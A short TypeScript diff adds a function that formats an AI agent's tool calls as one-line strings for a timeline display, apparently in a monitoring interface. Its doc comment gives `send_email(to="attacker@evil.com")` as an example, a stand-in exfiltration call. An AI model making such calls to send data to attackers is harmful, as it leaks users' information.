@@ -136,6 +136,20 @@ export function shortHash(hash: string | null | undefined, chars = 4): string {
   return `${hash.slice(0, chars)}…${hash.slice(-chars)}`;
 }
 
+/**
+ * A tool call as a readable one-liner, e.g. `send_email(to="attacker@evil.com")`.
+ * Long calls are cut at `maxLength` characters so timeline cards stay one line.
+ */
+export function formatCall(tool: string, args: Record<string, unknown>, maxLength = 72): string {
+  const parts = Object.entries(args).map(([key, value]) => {
+    if (typeof value === 'string') return `${key}="${value}"`;
+    if (Array.isArray(value) && value.length === 1 && typeof value[0] === 'string') return `${key}="${value[0]}"`;
+    return `${key}=${formatArgs(value, 40)}`;
+  });
+  const text = `${tool}(${parts.join(', ')})`;
+  return text.length > maxLength ? `${text.slice(0, maxLength - 2)}…)` : text;
+}
+
 /** Compact one-line JSON for showing tool arguments, truncated to `maxLength`. */
 export function formatArgs(value: unknown, maxLength = 80): string {
   let text: string;
